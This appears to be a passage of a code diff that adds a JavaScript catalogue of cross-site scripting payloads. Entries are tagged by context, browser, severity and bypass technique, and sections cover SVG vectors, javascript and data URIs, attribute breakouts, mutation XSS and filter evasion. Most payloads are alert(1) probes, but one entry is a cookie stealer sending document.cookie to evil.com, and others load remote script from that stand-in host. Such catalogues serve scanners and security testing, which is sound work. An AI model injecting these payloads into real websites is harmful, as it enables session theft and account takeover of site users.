+   702→   702→    category: 'event-handler',
+   703→   703→    context: ['html-body'],
+   704→   704→    browser: ['all'],
+   705→   705→    description: 'JavaScript form action',
+   706→   706→    severity: 'high',
+   707→   707→    bypassTechnique: 'javascript-uri',
+   708→   708→    requiresInteraction: true,
+   709→   709→    cspBypass: true,
+   710→   710→    obfuscationLevel: 0
+   711→   711→  },
+   712→   712→  {
+   713→   713→    id: 'EVT-020',
+   714→   714→    payload: '<button formaction="javascript:alert(1)">CLICK</button>',
+   715→   715→    category: 'event-handler',
+   716→   716→    context: ['html-body'],
+   717→   717→    browser: ['all'],
+   718→   718→    description: 'Button formaction override',
+   719→   719→    severity: 'high',
+   720→   720→    bypassTechnique: 'javascript-uri',
+   721→   721→    requiresInteraction: true,
+   722→   722→    cspBypass: true,
+   723→   723→    obfuscationLevel: 0
+   724→   724→  },
+   725→   725→  {
+   726→   726→    id: 'EVT-021',
+   727→   727→    payload: '<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>',
+   728→   728→    category: 'mutation-xss',
+   729→   729→    context: ['html-body', 'inner-html'],
+   730→   730→    browser: ['IE', 'Edge', 'Safari'],
+   731→   731→    description: 'Mutation XSS via math namespace confusion',
+   732→   732→    severity: 'critical',
+   733→   733→    bypassTechnique: 'mXSS',
+   734→   734→    requiresInteraction: false,
+   735→   735→    cspBypass: false,
+   736→   736→    obfuscationLevel: 3
+   737→   737→  },
+   738→   738→  {
+   739→   739→    id: 'EVT-022',
+   740→   740→    payload: '<noscript><p title="</noscript><img src=x onerror=alert(1)">',
+   741→   741→    category: 'mutation-xss',
+   742→   742→    context: ['html-body'],
+   743→   743→    browser: ['IE', 'Safari'],
+   744→   744→    description: 'mXSS via noscript parsing difference',
+   745→   745→    severity: 'critical',
+   746→   746→    bypassTechnique: 'mXSS',
+   747→   747→    requiresInteraction: false,
+   748→   748→    cspBypass: false,
+   749→   749→    obfuscationLevel: 3
+   750→   750→  },
+   751→   751→  {
+   752→   752→    id: 'EVT-023',
+   753→   753→    payload: '<div><img src=x onerror=alert(1)></div>',
+   754→   754→    category: 'event-handler',
+   755→   755→    context: ['inner-html'],
+   756→   756→    browser: ['all'],
+   757→   757→    description: 'Standard div innerHTML injection',
+   758→   758→    severity: 'high',
+   759→   759→    bypassTechnique: 'none',
+   760→   760→    requiresInteraction: false,
+   761→   761→    cspBypass: false,
+   762→   762→    obfuscationLevel: 0
+   763→   763→  },
+   764→   764→  {
+   765→   765→    id: 'EVT-024',
+   766→   766→    payload: '<img src=`x` onerror=alert(1)>',
+   767→   767→    category: 'event-handler',
+   768→   768→    context: ['html-body', 'inner-html'],
+   769→   769→    browser: ['IE'],
+   770→   770→    description: 'Backtick attribute value',
+   771→   771→    severity: 'high',
+   772→   772→    bypassTechnique: 'quote-variation',
+   773→   773→    requiresInteraction: false,
+   774→   774→    cspBypass: false,
+   775→   775→    obfuscationLevel: 1
+   776→   776→  },
+   777→   777→  {
+   778→   778→    id: 'EVT-025',
+   779→   779→    payload: '<img src=x onerror        =alert(1)>',
+   780→   780→    category: 'event-handler',
+   781→   781→    context: ['html-body', 'inner-html'],
+   782→   782→    browser: ['all'],
+   783→   783→    description: 'Tab before equals sign',
+   784→   784→    severity: 'high',
+   785→   785→    bypassTechnique: 'whitespace',
+   786→   786→    requiresInteraction: false,
+   787→   787→    cspBypass: false,
+   788→   788→    obfuscationLevel: 1
+   789→   789→  },
+   790→   790→  {
+   791→   791→    id: 'EVT-026',
+   792→   792→    payload: '<img src=x onerror\n=alert(1)>',
+   793→   793→    category: 'event-handler',
+   794→   794→    context: ['html-body', 'inner-html'],
+   795→   795→    browser: ['all'],
+   796→   796→    description: 'Newline before equals sign',
+   797→   797→    severity: 'high',
+   798→   798→    bypassTechnique: 'whitespace',
+   799→   799→    requiresInteraction: false,
+   800→   800→    cspBypass: false,
+   801→   801→    obfuscationLevel: 1
+   802→   802→  },
+   803→   803→
+   804→   804→  // ==========================================================================
+   805→   805→  // SVG-BASED PAYLOADS
+   806→   806→  // ==========================================================================
+   807→   807→  {
+   808→   808→    id: 'SVG-001',
+   809→   809→    payload: '<svg onload=alert(1)>',
+   810→   810→    category: 'svg-based',
+   811→   811→    context: ['html-body', 'inner-html'],
+   812→   812→    browser: ['all'],
+   813→   813→    description: 'Basic SVG onload',
+   814→   814→    severity: 'critical',
+   815→   815→    bypassTechnique: 'none',
+   816→   816→    requiresInteraction: false,
+   817→   817→    cspBypass: false,
+   818→   818→    obfuscationLevel: 0
+   819→   819→  },
+   820→   820→  {
+   821→   821→    id: 'SVG-002',
+   822→   822→    payload: '<svg/onload=alert(1)>',
+   823→   823→    category: 'svg-based',
+   824→   824→    context: ['html-body', 'inner-html'],
+   825→   825→    browser: ['all'],
+   826→   826→    description: 'SVG with slash separator',
+   827→   827→    severity: 'critical',
+   828→   828→    bypassTechnique: 'separator',
+   829→   829→    requiresInteraction: false,
+   830→   830→    cspBypass: false,
+   831→   831→    obfuscationLevel: 1
+   832→   832→  },
+   833→   833→  {
+   834→   834→    id: 'SVG-003',
+   835→   835→    payload: '<svg\t onload=alert(1)>',
+   836→   836→    category: 'svg-based',
+   837→   837→    context: ['html-body', 'inner-html'],
+   838→   838→    browser: ['all'],
+   839→   839→    description: 'SVG with tab whitespace',
+   840→   840→    severity: 'critical',
+   841→   841→    bypassTechnique: 'whitespace',
+   842→   842→    requiresInteraction: false,
+   843→   843→    cspBypass: false,
+   844→   844→    obfuscationLevel: 1
+   845→   845→  },
+   846→   846→  {
+   847→   847→    id: 'SVG-004',
+   848→   848→    payload: '<svg\nonload=alert(1)>',
+   849→   849→    category: 'svg-based',
+   850→   850→    context: ['html-body', 'inner-html'],
+   851→   851→    browser: ['all'],
+   852→   852→    description: 'SVG with newline',
+   853→   853→    severity: 'critical',
+   854→   854→    bypassTechnique: 'whitespace',
+   855→   855→    requiresInteraction: false,
+   856→   856→    cspBypass: false,
+   857→   857→    obfuscationLevel: 1
+   858→   858→  },
+   859→   859→  {
+   860→   860→    id: 'SVG-005',
+   861→   861→    payload: '<svg<!--comment-->onload=alert(1)>',
+   862→   862→    category: 'svg-based',
+   863→   863→    context: ['html-body', 'inner-html'],
+   864→   864→    browser: ['all'],
+   865→   865→    description: 'SVG with HTML comment in tag',
+   866→   866→    severity: 'critical',
+   867→   867→    bypassTechnique: 'comment-injection',
+   868→   868→    requiresInteraction: false,
+   869→   869→    cspBypass: false,
+   870→   870→    obfuscationLevel: 2
+   871→   871→  },
+   872→   872→  {
+   873→   873→    id: 'SVG-006',
+   874→   874→    payload: '<svg/onload=alert(1)//',
+   875→   875→    category: 'svg-based',
+   876→   876→    context: ['html-body', 'inner-html'],
+   877→   877→    browser: ['all'],
+   878→   878→    description: 'SVG with trailing comment',
+   879→   879→    severity: 'critical',
+   880→   880→    bypassTechnique: 'trailing-comment',
+   881→   881→    requiresInteraction: false,
+   882→   882→    cspBypass: false,
+   883→   883→    obfuscationLevel: 1
+   884→   884→  },
+   885→   885→  {
+   886→   886→    id: 'SVG-007',
+   887→   887→    payload: '<svg a=alert(1) b=1 onload=alert(1)>',
+   888→   888→    category: 'svg-based',
+   889→   889→    context: ['html-body', 'inner-html'],
+   890→   890→    browser: ['all'],
+   891→   891→    description: 'SVG with extra attributes',
+   892→   892→    severity: 'critical',
+   893→   893→    bypassTechnique: 'attribute-obfuscation',
+   894→   894→    requiresInteraction: false,
+   895→   895→    cspBypass: false,
+   896→   896→    obfuscationLevel: 1
+   897→   897→  },
+   898→   898→  {
+   899→   899→    id: 'SVG-008',
+   900→   900→    payload: '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+   901→   901→    category: 'svg-based',
+   902→   902→    context: ['html-body', 'inner-html'],
+   903→   903→    browser: ['all'],
+   904→   904→    description: 'SVG animate onbegin event',
+   905→   905→    severity: 'critical',
+   906→   906→    bypassTechnique: 'none',
+   907→   907→    requiresInteraction: false,
+   908→   908→    cspBypass: false,
+   909→   909→    obfuscationLevel: 0
+   910→   910→  },
+   911→   911→  {
+   912→   912→    id: 'SVG-009',
+   913→   913→    payload: '<svg><set onbegin=alert(1) attributeName=x to=1>',
+   914→   914→    category: 'svg-based',
+   915→   915→    context: ['html-body', 'inner-html'],
+   916→   916→    browser: ['all'],
+   917→   917→    description: 'SVG set onbegin event',
+   918→   918→    severity: 'critical',
+   919→   919→    bypassTechnique: 'none',
+   920→   920→    requiresInteraction: false,
+   921→   921→    cspBypass: false,
+   922→   922→    obfuscationLevel: 0
+   923→   923→  },
+   924→   924→  {
+   925→   925→    id: 'SVG-010',
+   926→   926→    payload: '<svg><handler ev:event="load" xmlns:ev="http://www.w3.org/2001/xml-events">alert(1)</handler></svg>',
+   927→   927→    category: 'svg-based',
+   928→   928→    context: ['html-body', 'inner-html'],
+   929→   929→    browser: ['Firefox', 'old-browsers'],
+   930→   930→    description: 'SVG XML event handler',
+   931→   931→    severity: 'high',
+   932→   932→    bypassTechnique: 'xml-events',
+   933→   933→    requiresInteraction: false,
+   934→   934→    cspBypass: false,
+   935→   935→    obfuscationLevel: 2
+   936→   936→  },
+   937→   937→  {
+   938→   938→    id: 'SVG-011',
+   939→   939→    payload: '<svg><script>alert&#40;1&#41;</script></svg>',
+   940→   940→    category: 'svg-based',
+   941→   941→    context: ['html-body', 'inner-html'],
+   942→   942→    browser: ['all'],
+   943→   943→    description: 'SVG script with entity encoding',
+   944→   944→    severity: 'critical',
+   945→   945→    bypassTechnique: 'entity-encoding',
+   946→   946→    requiresInteraction: false,
+   947→   947→    cspBypass: false,
+   948→   948→    obfuscationLevel: 1
+   949→   949→  },
+   950→   950→  {
+   951→   951→    id: 'SVG-012',
+   952→   952→    payload: '<svg><foreignObject><iframe src="javascript:alert(1)"></iframe></foreignObject></svg>',
+   953→   953→    category: 'svg-based',
+   954→   954→    context: ['html-body', 'inner-html'],
+   955→   955→    browser: ['all'],
+   956→   956→    description: 'SVG foreignObject iframe',
+   957→   957→    severity: 'critical',
+   958→   958→    bypassTechnique: 'foreign-object',
+   959→   959→    requiresInteraction: false,
+   960→   960→    cspBypass: true,
+   961→   961→    obfuscationLevel: 2
+   962→   962→  },
+   963→   963→  {
+   964→   964→    id: 'SVG-013',
+   965→   965→    payload: '<svg><use xlink:href="data:image/svg+xml,<svg onload=alert(1)>"/>',
+   966→   966→    category: 'svg-based',
+   967→   967→    context: ['html-body', 'inner-html'],
+   968→   968→    browser: ['all'],
+   969→   969→    description: 'SVG use with data URI',
+   970→   970→    severity: 'critical',
+   971→   971→    bypassTechnique: 'data-uri',
+   972→   972→    requiresInteraction: false,
+   973→   973→    cspBypass: true,
+   974→   974→    obfuscationLevel: 2
+   975→   975→  },
+   976→   976→  {
+   977→   977→    id: 'SVG-014',
+   978→   978→    payload: '<svg><script>&#97;&#108;&#101;&#114;&#116;(1)</script></svg>',
+   979→   979→    category: 'svg-based',
+   980→   980→    context: ['html-body', 'inner-html'],
+   981→   981→    browser: ['all'],
+   982→   982→    description: 'SVG script with decimal entities',
+   983→   983→    severity: 'critical',
+   984→   984→    bypassTechnique: 'entity-encoding',
+   985→   985→    requiresInteraction: false,
+   986→   986→    cspBypass: false,
+   987→   987→    obfuscationLevel: 1
+   988→   988→  },
+   989→   989→  {
+   990→   990→    id: 'SVG-015',
+   991→   991→    payload: '<svg><script>\u0061lert(1)</script></svg>',
+   992→   992→    category: 'svg-based',
+   993→   993→    context: ['html-body', 'inner-html'],
+   994→   994→    browser: ['all'],
+   995→   995→    description: 'SVG script with unicode escape',
+   996→   996→    severity: 'critical',
+   997→   997→    bypassTechnique: 'unicode-escape',
+   998→   998→    requiresInteraction: false,
+   999→   999→    cspBypass: false,
+  1000→  1000→    obfuscationLevel: 2
+  1001→  1001→  },
+  1002→  1002→
+  1003→  1003→  // ==========================================================================
+  1004→  1004→  // JAVASCRIPT/DATA URI PAYLOADS
+  1005→  1005→  // ==========================================================================
+  1006→  1006→  {
+  1007→  1007→    id: 'URI-001',
+  1008→  1008→    payload: 'javascript:alert(1)',
+  1009→  1009→    category: 'javascript-uri',
+  1010→  1010→    context: ['href-src', 'url'],
+  1011→  1011→    browser: ['all'],
+  1012→  1012→    description: 'Basic JavaScript URI',
+  1013→  1013→    severity: 'high',
+  1014→  1014→    bypassTechnique: 'none',
+  1015→  1015→    requiresInteraction: true,
+  1016→  1016→    cspBypass: true,
+  1017→  1017→    obfuscationLevel: 0
+  1018→  1018→  },
+  1019→  1019→  {
+  1020→  1020→    id: 'URI-002',
+  1021→  1021→    payload: 'javascript:void(document.location="http://evil.com/?c="+document.cookie)',
+  1022→  1022→    category: 'javascript-uri',
+  1023→  1023→    context: ['href-src', 'url'],
+  1024→  1024→    browser: ['all'],
+  1025→  1025→    description: 'JavaScript cookie stealer',
+  1026→  1026→    severity: 'critical',
+  1027→  1027→    bypassTechnique: 'none',
+  1028→  1028→    requiresInteraction: true,
+  1029→  1029→    cspBypass: true,
+  1030→  1030→    obfuscationLevel: 0
+  1031→  1031→  },
+  1032→  1032→  {
+  1033→  1033→    id: 'URI-003',
+  1034→  1034→    payload: 'java      script:alert(1)',
+  1035→  1035→    category: 'javascript-uri',
+  1036→  1036→    context: ['href-src', 'url'],
+  1037→  1037→    browser: ['IE6', 'IE7'],
+  1038→  1038→    description: 'Tab in javascript protocol',
+  1039→  1039→    severity: 'high',
+  1040→  1040→    bypassTechnique: 'protocol-whitespace',
+  1041→  1041→    requiresInteraction: true,
+  1042→  1042→    cspBypass: true,
+  1043→  1043→    obfuscationLevel: 2
+  1044→  1044→  },
+  1045→  1045→  {
+  1046→  1046→    id: 'URI-004',
+  1047→  1047→    payload: 'java\nscript:alert(1)',
+  1048→  1048→    category: 'javascript-uri',
+  1049→  1049→    context: ['href-src', 'url'],
+  1050→  1050→    browser: ['IE6', 'IE7'],
+  1051→  1051→    description: 'Newline in javascript protocol',
+  1052→  1052→    severity: 'high',
+  1053→  1053→    bypassTechnique: 'protocol-whitespace',
+  1054→  1054→    requiresInteraction: true,
+  1055→  1055→    cspBypass: true,
+  1056→  1056→    obfuscationLevel: 2
+  1057→  1057→  },
+  1058→  1058→  {
+  1059→  1059→    id: 'URI-005',
+  1060→  1060→    payload: '&#106;avascript:alert(1)',
+  1061→  1061→    category: 'javascript-uri',
+  1062→  1062→    context: ['href-src', 'url'],
+  1063→  1063→    browser: ['IE', 'Safari'],
+  1064→  1064→    description: 'Entity encoded javascript:',
+  1065→  1065→    severity: 'high',
+  1066→  1066→    bypassTechnique: 'entity-encoding',
+  1067→  1067→    requiresInteraction: true,
+  1068→  1068→    cspBypass: true,
+  1069→  1069→    obfuscationLevel: 2
+  1070→  1070→  },
+  1071→  1071→  {
+  1072→  1072→    id: 'URI-006',
+  1073→  1073→    payload: '&#x6A;avascript:alert(1)',
+  1074→  1074→    category: 'javascript-uri',
+  1075→  1075→    context: ['href-src', 'url'],
+  1076→  1076→    browser: ['IE', 'Safari'],
+  1077→  1077→    description: 'Hex entity encoded javascript:',
+  1078→  1078→    severity: 'high',
+  1079→  1079→    bypassTechnique: 'hex-entity',
+  1080→  1080→    requiresInteraction: true,
+  1081→  1081→    cspBypass: true,
+  1082→  1082→    obfuscationLevel: 2
+  1083→  1083→  },
+  1084→  1084→  {
+  1085→  1085→    id: 'URI-007',
+  1086→  1086→    payload: '\u006A\u0061\u0076\u0061\u0073\u0063\u0072\u0069\u0070\u0074:alert(1)',
+  1087→  1087→    category: 'javascript-uri',
+  1088→  1088→    context: ['href-src', 'url'],
+  1089→  1089→    browser: ['all'],
+  1090→  1090→    description: 'Unicode escaped javascript:',
+  1091→  1091→    severity: 'high',
+  1092→  1092→    bypassTechnique: 'unicode-escape',
+  1093→  1093→    requiresInteraction: true,
+  1094→  1094→    cspBypass: true,
+  1095→  1095→    obfuscationLevel: 2
+  1096→  1096→  },
+  1097→  1097→  {
+  1098→  1098→    id: 'URI-008',
+  1099→  1099→    payload: 'data:text/html,<script>alert(1)</script>',
+  1100→  1100→    category: 'data-uri',
+  1101→  1101→    context: ['href-src', 'src'],
+  1102→  1102→    browser: ['all'],
+  1103→  1103→    description: 'Data URI with HTML content',
+  1104→  1104→    severity: 'critical',
+  1105→  1105→    bypassTechnique: 'data-uri',
+  1106→  1106→    requiresInteraction: true,
+  1107→  1107→    cspBypass: true,
+  1108→  1108→    obfuscationLevel: 0
+  1109→  1109→  },
+  1110→  1110→  {
+  1111→  1111→    id: 'URI-009',
+  1112→  1112→    payload: 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==',
+  1113→  1113→    category: 'data-uri',
+  1114→  1114→    context: ['href-src', 'src'],
+  1115→  1115→    browser: ['all'],
+  1116→  1116→    description: 'Base64 encoded data URI',
+  1117→  1117→    severity: 'critical',
+  1118→  1118→    bypassTechnique: 'base64-encoding',
+  1119→  1119→    requiresInteraction: true,
+  1120→  1120→    cspBypass: true,
+  1121→  1121→    obfuscationLevel: 1
+  1122→  1122→  },
+  1123→  1123→  {
+  1124→  1124→    id: 'URI-010',
+  1125→  1125→    payload: 'data:text/html;charset=utf-8,%3Cscript%3Ealert(1)%3C/script%3E',
+  1126→  1126→    category: 'data-uri',
+  1127→  1127→    context: ['href-src', 'src'],
+  1128→  1128→    browser: ['all'],
+  1129→  1129→    description: 'URL-encoded data URI',
+  1130→  1130→    severity: 'critical',
+  1131→  1131→    bypassTechnique: 'url-encoding',
+  1132→  1132→    requiresInteraction: true,
+  1133→  1133→    cspBypass: true,
+  1134→  1134→    obfuscationLevel: 1
+  1135→  1135→  },
+  1136→  1136→
+  1137→  1137→  // ==========================================================================
+  1138→  1138→  // ATTRIBUTE INJECTION PAYLOADS
+  1139→  1139→  // ==========================================================================
+  1140→  1140→  {
+  1141→  1141→    id: 'ATT-001',
+  1142→  1142→    payload: '" onclick="alert(1)',
+  1143→  1143→    category: 'attribute-injection',
+  1144→  1144→    context: ['html-attribute'],
+  1145→  1145→    browser: ['all'],
+  1146→  1146→    description: 'Break double-quoted attribute value',
+  1147→  1147→    severity: 'high',
+  1148→  1148→    bypassTechnique: 'attribute-breakout',
+  1149→  1149→    requiresInteraction: true,
+  1150→  1150→    cspBypass: false,
+  1151→  1151→    obfuscationLevel: 0
+  1152→  1152→  },
+  1153→  1153→  {
+  1154→  1154→    id: 'ATT-002',
+  1155→  1155→    payload: "' onclick='alert(1)",
+  1156→  1156→    category: 'attribute-injection',
+  1157→  1157→    context: ['html-attribute'],
+  1158→  1158→    browser: ['all'],
+  1159→  1159→    description: 'Break single-quoted attribute value',
+  1160→  1160→    severity: 'high',
+  1161→  1161→    bypassTechnique: 'attribute-breakout',
+  1162→  1162→    requiresInteraction: true,
+  1163→  1163→    cspBypass: false,
+  1164→  1164→    obfuscationLevel: 0
+  1165→  1165→  },
+  1166→  1166→  {
+  1167→  1167→    id: 'ATT-003',
+  1168→  1168→    payload: '" onmouseover="alert(1)',
+  1169→  1169→    category: 'attribute-injection',
+  1170→  1170→    context: ['html-attribute'],
+  1171→  1171→    browser: ['all'],
+  1172→  1172→    description: 'Attribute breakout with mouseover',
+  1173→  1173→    severity: 'medium',
+  1174→  1174→    bypassTechnique: 'attribute-breakout',
+  1175→  1175→    requiresInteraction: true,
+  1176→  1176→    cspBypass: false,
+  1177→  1177→    obfuscationLevel: 0
+  1178→  1178→  },
+  1179→  1179→  {
+  1180→  1180→    id: 'ATT-004',
+  1181→  1181→    payload: '" onfocus="alert(1)" autofocus="',
+  1182→  1182→    category: 'attribute-injection',
+  1183→  1183→    context: ['html-attribute'],
+  1184→  1184→    browser: ['all'],
+  1185→  1185→    description: 'Attribute breakout with autofocus',
+  1186→  1186→    severity: 'high',
+  1187→  1187→    bypassTechnique: 'attribute-breakout',
+  1188→  1188→    requiresInteraction: false,
+  1189→  1189→    cspBypass: false,
+  1190→  1190→    obfuscationLevel: 0
+  1191→  1191→  },
+  1192→  1192→  {
+  1193→  1193→    id: 'ATT-005',
+  1194→  1194→    payload: '" onblur="alert(1)" autofocus="',
+  1195→  1195→    category: 'attribute-injection',
+  1196→  1196→    context: ['html-attribute'],
+  1197→  1197→    browser: ['all'],
+  1198→  1198→    description: 'Attribute breakout with blur event',
+  1199→  1199→    severity: 'medium',
+  1200→  1200→    bypassTechnique: 'attribute-breakout',
+  1201→  1201→    requiresInteraction: true,
+  1202→  1202→    cspBypass: false,
+  1203→  1203→    obfuscationLevel: 0
+  1204→  1204→  },
+  1205→  1205→  {
+  1206→  1206→    id: 'ATT-006',
+  1207→  1207→    payload: '"><script>alert(1)</script>',
+  1208→  1208→    category: 'attribute-injection',
+  1209→  1209→    context: ['html-attribute', 'html-body'],
+  1210→  1210→    browser: ['all'],
+  1211→  1211→    description: 'Complete attribute and tag breakout',
+  1212→  1212→    severity: 'critical',
+  1213→  1213→    bypassTechnique: 'full-breakout',
+  1214→  1214→    requiresInteraction: false,
+  1215→  1215→    cspBypass: false,
+  1216→  1216→    obfuscationLevel: 0
+  1217→  1217→  },
+  1218→  1218→  {
+  1219→  1219→    id: 'ATT-007',
+  1220→  1220→    payload: "'><script>alert(1)</script>",
+  1221→  1221→    category: 'attribute-injection',
+  1222→  1222→    context: ['html-attribute', 'html-body'],
+  1223→  1223→    browser: ['all'],
+  1224→  1224→    description: 'Single quote complete breakout',
+  1225→  1225→    severity: 'critical',
+  1226→  1226→    bypassTechnique: 'full-breakout',
+  1227→  1227→    requiresInteraction: false,
+  1228→  1228→    cspBypass: false,
+  1229→  1229→    obfuscationLevel: 0
+  1230→  1230→  },
+  1231→  1231→  {
+  1232→  1232→    id: 'ATT-008',
+  1233→  1233→    payload: '"><img src=x onerror=alert(1)>',
+  1234→  1234→    category: 'attribute-injection',
+  1235→  1235→    context: ['html-attribute', 'html-body'],
+  1236→  1236→    browser: ['all'],
+  1237→  1237→    description: 'Attribute breakout to img handler',
+  1238→  1238→    severity: 'critical',
+  1239→  1239→    bypassTechnique: 'full-breakout',
+  1240→  1240→    requiresInteraction: false,
+  1241→  1241→    cspBypass: false,
+  1242→  1242→    obfuscationLevel: 0
+  1243→  1243→  },
+  1244→  1244→  {
+  1245→  1245→    id: 'ATT-009',
+  1246→  1246→    payload: "'><svg onload=alert(1)>",
+  1247→  1247→    category: 'attribute-injection',
+  1248→  1248→    context: ['html-attribute', 'html-body'],
+  1249→  1249→    browser: ['all'],
+  1250→  1250→    description: 'Single quote breakout to svg',
+  1251→  1251→    severity: 'critical',
+  1252→  1252→    bypassTechnique: 'full-breakout',
+  1253→  1253→    requiresInteraction: false,
+  1254→  1254→    cspBypass: false,
+  1255→  1255→    obfuscationLevel: 0
+  1256→  1256→  },
+  1257→  1257→  {
+  1258→  1258→    id: 'ATT-010',
+  1259→  1259→    payload: `" style="background:url(javascript:alert(1))`,
+  1260→  1260→    category: 'attribute-injection',
+  1261→  1261→    context: ['html-attribute'],
+  1262→  1262→    browser: ['IE'],
+  1263→  1263→    description: 'Style injection via attribute breakout',
+  1264→  1264→    severity: 'high',
+  1265→  1265→    bypassTechnique: 'style-injection',
+  1266→  1266→    requiresInteraction: false,
+  1267→  1267→    cspBypass: true,
+  1268→  1268→    obfuscationLevel: 1
+  1269→  1269→  },
+  1270→  1270→  {
+  1271→  1271→    id: 'ATT-011',
+  1272→  1272→    payload: `' style='-moz-binding:url(http://evil.com/xss.xml#xss)`,
+  1273→  1273→    category: 'attribute-injection',
+  1274→  1274→    context: ['html-attribute'],
+  1275→  1275→    browser: ['Firefox-old'],
+  1276→  1276→    description: 'Mozilla binding injection',
+  1277→  1277→    severity: 'high',
+  1278→  1278→    bypassTechnique: 'mozilla-binding',
+  1279→  1279→    requiresInteraction: false,
+  1280→  1280→    cspBypass: true,
+  1281→  1281→    obfuscationLevel: 2
+  1282→  1282→  },
+  1283→  1283→  {
+  1284→  1284→    id: 'ATT-012',
+  1285→  1285→    payload: `" x="y" onfocus="alert(1)" autofocus="`,
+  1286→  1286→    category: 'attribute-injection',
+  1287→  1287→    context: ['html-attribute'],
+  1288→  1288→    browser: ['all'],
+  1289→  1289→    description: 'Multiple attribute injection',
+  1290→  1290→    severity: 'high',
+  1291→  1291→    bypassTechnique: 'multi-attribute',
+  1292→  1292→    requiresInteraction: false,
+  1293→  1293→    cspBypass: false,
+  1294→  1294→    obfuscationLevel: 1
+  1295→  1295→  },
+  1296→  1296→
+  1297→  1297→  // ==========================================================================
+  1298→  1298→  // FILTER BYPASS PAYLOADS
+  1299→  1299→  // ==========================================================================
+  1300→  1300→  {
+  1301→  1301→    id: 'BYP-001',
+  1302→  1302→    payload: '<ScrIpT>alert(1)</ScRiPt>',
+  1303→  1303→    category: 'filter-bypass',
+  1304→  1304→    context: ['html-body'],
+  1305→  1305→    browser: ['IE', 'Edge'],
+  1306→  1306→    description: 'Mixed case script tag',
+  1307→  1307→    severity: 'critical',
+  1308→  1308→    bypassTechnique: 'case-mixing',
+  1309→  1309→    requiresInteraction: false,
+  1310→  1310→    cspBypass: false,
+  1311→  1311→    obfuscationLevel: 1
+  1312→  1312→  },
+  1313→  1313→  {
+  1314→  1314→    id: 'BYP-002',
+  1315→  1315→    payload: '<IMG SRC=x ONERROR=alert(1)>',
+  1316→  1316→    category: 'filter-bypass',
+  1317→  1317→    context: ['html-body'],
+  1318→  1318→    browser: ['all'],
+  1319→  1319→    description: 'Uppercase img tag',
+  1320→  1320→    severity: 'critical',
+  1321→  1321→    bypassTechnique: 'uppercase',
+  1322→  1322→    requiresInteraction: false,
+  1323→  1323→    cspBypass: false,
+  1324→  1324→    obfuscationLevel: 0
+  1325→  1325→  },
+  1326→  1326→  {
+  1327→  1327→    id: 'BYP-003',
+  1328→  1328→    payload: '<img src=x oNeRrOr=alert(1)>',
+  1329→  1329→    category: 'filter-bypass',
+  1330→  1330→    context: ['html-body'],
+  1331→  1331→    browser: ['all'],
+  1332→  1332→    description: 'Mixed case event handler',
+  1333→  1333→    severity: 'critical',
+  1334→  1334→    bypassTechnique: 'case-mixing',
+  1335→  1335→    requiresInteraction: false,
+  1336→  1336→    cspBypass: false,
+  1337→  1337→    obfuscationLevel: 1
+  1338→  1338→  },
+  1339→  1339→  {
+  1340→  1340→    id: 'BYP-004',
+  1341→  1341→    payload: '<script/src=http://evil.com/xss.js></script>',
+  1342→  1342→    category: 'filter-bypass',
+  1343→  1343→    context: ['html-body'],
+  1344→  1344→    browser: ['IE'],
+  1345→  1345→    description: 'Slash instead of space in script',
+  1346→  1346→    severity: 'critical',
+  1347→  1347→    bypassTechnique: 'separator-substitution',
+  1348→  1348→    requiresInteraction: false,
+  1349→  1349→    cspBypass: true,
+  1350→  1350→    obfuscationLevel: 1
+  1351→  1351→  },
+  1352→  1352→  {
+  1353→  1353→    id: 'BYP-005',
+  1354→  1354→    payload: '<script>alert(1)</script\x00>',
+  1355→  1355→    category: 'filter-bypass',
+  1356→  1356→    context: ['html-body'],
+  1357→  1357→    browser: ['IE', 'old-browsers'],
+  1358→  1358→    description: 'Null byte at end of tag',
+  1359→  1359→    severity: 'critical',
+  1360→  1360→    bypassTechnique: 'null-byte',
+  1361→  1361→    requiresInteraction: false,
+  1362→  1362→    cspBypass: false,
+  1363→  1363→    obfuscationLevel: 2
+  1364→  1364→  },
+  1365→  1365→  {
+  1366→  1366→    id: 'BYP-006',
+  1367→  1367→    payload: '<scr\x00ipt>alert(1)</script>',
+  1368→  1368→    category: 'filter-bypass',
+  1369→  1369→    context: ['html-body'],
+  1370→  1370→    browser: ['IE6', 'IE7'],
+  1371→  1371→    description: 'Null byte in script tag name',
+  1372→  1372→    severity: 'critical',
+  1373→  1373→    bypassTechnique: 'null-byte',
+  1374→  1374→    requiresInteraction: false,
+  1375→  1375→    cspBypass: false,
+  1376→  1376→    obfuscationLevel: 2
+  1377→  1377→  },
+  1378→  1378→  {
+  1379→  1379→    id: 'BYP-007',
+  1380→  1380→    payload: '<a/href="javascript:alert(1)">click</a>',
+  1381→  1381→    category: 'filter-bypass',
+  1382→  1382→    context: ['html-body'],
+  1383→  1383→    browser: ['IE'],
+  1384→  1384→    description: 'Slash in tag for href',
+  1385→  1385→    severity: 'high',
+  1386→  1386→    bypassTechnique: 'separator-substitution',
+  1387→  1387→    requiresInteraction: true,
+  1388→  1388→    cspBypass: true,
+  1389→  1389→    obfuscationLevel: 1
+  1390→  1390→  },
+  1391→  1391→  {
+  1392→  1392→    id: 'BYP-008',
+  1393→  1393→    payload: '"&gt;&lt;script&gt;alert(1)&lt;/script&gt;',
+  1394→  1394→    category: 'filter-bypass',
+  1395→  1395→    context: ['html-attribute'],
+  1396→  1396→    browser: ['all'],
+  1397→  1397→    description: 'Double encoding attempt',
+  1398→  1398→    severity: 'high',
+  1399→  1399→    bypassTechnique: 'double-encoding',
+  1400→  1400→    requiresInteraction: false,
+  1401→  1401→    cspBypass: false,
+  1402→  1402→    obfuscationLevel: 2
+  1403→  1403→  },
+  1404→  1404→  {
+  1405→  1405→    id: 'BYP-009',
+  1406→  1406→    payload: '%3Cscript%3Ealert(1)%3C/script%3E',
+  1407→  1407→    category: 'filter-bypass',
+  1408→  1408→    context: ['url'],
+  1409→  1409→    browser: ['all'],
+  1410→  1410→    description: 'URL-encoded script tag',
+  1411→  1411→    severity: 'high',
+  1412→  1412→    bypassTechnique: 'url-encoding',
+  1413→  1413→    requiresInteraction: false,
+  1414→  1414→    cspBypass: false,
+  1415→  1415→    obfuscationLevel: 1
+  1416→  1416→  },
+  1417→  1417→  {
+  1418→  1418→    id: 'BYP-010',
+  1419→  1419→    payload: '&#60;script&#62;alert(1)&#60;/script&#62;',
+  1420→  1420→    category: 'filter-bypass',
+  1421→  1421→    context: ['html-body'],
+  1422→  1422→    browser: ['all'],
+  1423→  1423→    description: 'Decimal entity encoded brackets',
